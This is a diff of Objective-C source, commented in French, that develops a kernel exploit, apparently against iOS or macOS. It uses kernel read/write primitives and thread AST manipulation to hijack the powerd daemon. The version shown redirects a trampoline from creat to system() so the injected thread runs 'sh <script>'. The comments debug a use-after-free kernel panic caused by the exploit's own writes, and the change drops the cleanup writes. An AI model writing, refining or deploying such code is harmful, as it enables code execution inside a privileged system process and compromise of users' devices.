@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v205 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v206 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v205): budget d'operations reduit, temoin a la racine du conteneur =====
+        // ===== S39 (v206): system(), et on ne touche plus un fil libere =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2077,6 +2077,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // et v203), la paire p_sigmask/p_sigignore n'est plus ecrite (zero
         // chez powerd, mesure v166/v168), la purge ANE passe a 8 s et les
         // reprises a 6 tentatives de 400 ms.
+        //
+        // v206 : la livraison est prouvee.  v205 a livre (livre=1 a t=9 s) et
+        // creat a ete appele.  Le panic de 06:53:33 vient de notre boucle :
+        //   [threads]: element modified after free (off:1072,
+        //   val:0x000000800f000000, sz:2000, ptr:0xffffffe8d1b26890)
+        // ptr = le fil arme, off:1072 = 0x430 = l'AST, val = notre ecriture.
+        // Le fil a ete libere apres la livraison et l'iteration suivante a
+        // reecrit l'AST dessus.  On lit donc le siglist AVANT de reposer
+        // l'AST, on supprime le nettoyage (le fil n'existe plus), et le
+        // trampoline redevient system pour executer enfin le script.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
@@ -2347,7 +2357,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     void *ex = dlsym(RTLD_DEFAULT, "_exit");
                     uint64_t exitAddr = ((uint64_t)(uintptr_t)ex) &
                         0x7fffffffffULL;
-                    void *sy = dlsym(RTLD_DEFAULT, "creat");
+                    void *sy = dlsym(RTLD_DEFAULT, "system");
                     uint64_t systemAddr = ((uint64_t)(uintptr_t)sy) &
                         0x7fffffffffULL;
                     // v205 : plus de lecture de slide.  Les deux slides sont
@@ -2375,8 +2385,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int wTramp0 = wF2B(trampAddr, targetSystem);
                     b1bOps++;
                     char cmd[200] = {0};
-                    snprintf(cmd, sizeof(cmd), "%s",
-                             deliveredPath.fileSystemRepresentation);
+                    snprintf(cmd, sizeof(cmd), "sh %s",
+                             scriptPath.fileSystemRepresentation);
                     size_t cmdLen = strlen(cmd);
                     int nq = (int)((cmdLen + 1 + 7) / 8);
                     if (nq > 25) nq = 25;
@@ -2511,9 +2521,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
                     if (elapsed < (nextPoll + 1) * 3.0) continue;
                     nextPoll++;
-                    if (astOk == KRWStatusOK) {
-                        wF2B(bTh + 0x430, astBase | (0x80ULL << 32));
-                        b1bOps++;
+                    // v206 : l'AST n'est plus repose ici.  Le fil peut
+                    // avoir ete libere apres la livraison, et ecrire
+                    // dans un element libere fait paniquer la zone
+                    // (mesure du 31/12 06:53:33).  On lit d'abord.
+                    // wF2B(bTh + 0x430, astBase | (0x80ULL << 32));
+                    // b1bOps++;
                     }
                     uint64_t chk = 0;
                     uint32_t sl = 0;
@@ -2535,15 +2548,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
                 // ---------- 6) nettoyage : seulement si livre ----------
                 if (inject && delivered) {
-                    wF2B(dp + 0x190 + 31 * 8, 0);
-                    wF2B(dp + 0x190 + 0x100 + 31 * 8, 0);
+                    // v206 : pas de nettoyage.  Le fil est libere apres la
+                    // livraison ; ecrire dans son uthread fait paniquer.
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S39_CLEAN livre=1 — aucun nettoyage "
+                        @"(fil libere) ops=%d", b1bOps]];
+                    // (nettoyage supprime)
+                    // (nettoyage supprime)
                     if (have550) {
-                        wF2B(dp + 0x550, w550);
+                    // (nettoyage supprime)
                     }
                     if (haveSigw) {
-                        wF2B(bU + 0xf0, sigw2[0]);
+                    // (nettoyage supprime)
                     }
-                    b1bOps += 4;
+                    // (nettoyage supprime)
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S39_CLEAN livre=1 ops=%d", b1bOps]];
                 } else if (inject) {
